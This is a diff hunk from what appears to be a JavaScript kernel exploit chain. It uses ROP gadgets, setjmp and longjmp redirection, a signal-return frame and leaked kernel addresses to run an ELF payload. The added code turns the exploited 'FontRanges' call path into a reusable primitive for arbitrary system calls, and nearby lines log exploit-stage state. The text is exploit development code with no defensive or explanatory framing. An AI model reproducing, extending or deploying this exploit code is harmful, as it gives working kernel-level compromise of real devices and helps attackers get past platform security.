@@ -6465,6 +6465,19 @@ if (p12ElfEntryNum && p12OvrOk && p12SdkTestOk && p12RunPayload) {
  probePost('p12esc2-elx-pre', `entry=0x${p12ElfEntryNum.toString(16)}|args=0x${(stage.backing + 0x1D400).toString(16)}|getpid=0x${p12GetpidAddr.toString(16)}|kpipe=0x${p12KpPipeObj.toString(16)}|kdata=0x${p12KdataBase.toString(16)}|ovr=${p12OvrOk}|rwpipe=${p12LdPipeRfd},${p12LdPipeWfd}|rwpair=${p12LdMaster},${p12LdVictim}|k1=${k1Count}`);
  triggerK1(stage.backing + 0x1D400, p12ElfEntryNum);
  p12PayloadOut = stage_view.getInt32(0x1D520, true);
+
+ // Keep the working FontRanges call path for later payload sends. Capture a
+ // fresh return context for each call made after the bootstrap has returned.
+ native_context.payload_syscall = (id, args = []) => {
+  triggerK1(stage.backing + JMPBUF_ORIG, targets.setjmp_fn);
+  p12_frame(id, args[0] === undefined ? 0 : args[0], args[1] === undefined ? 0 : args[1], args[2] === undefined ? 0 : args[2], args[3], args[4], args[5]);
+  seed_result(RESULT_OFF);
+  seed_result(SIGFAIL_OFF);
+  setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+  triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+  if (result_is_seeded(RESULT_OFF)) throw new Error('PAYLOAD_SYSCALL_NOT_EXECUTED');
+  return BigInt.asIntN(64, p12fdReadQ(RESULT_OFF));
+ };
  probePost('p12esc2-elx-ret', `out=${p12PayloadOut}|entry=0x${p12ElfEntryNum.toString(16)}|k1=${k1Count}`);
 } else {
  probePost('p12esc2-elx-skip', `entry=0x${p12ElfEntryNum.toString(16)}|ovr=${p12OvrOk}|sdk=${p12SdkTestOk}|k1=${k1Count}`);
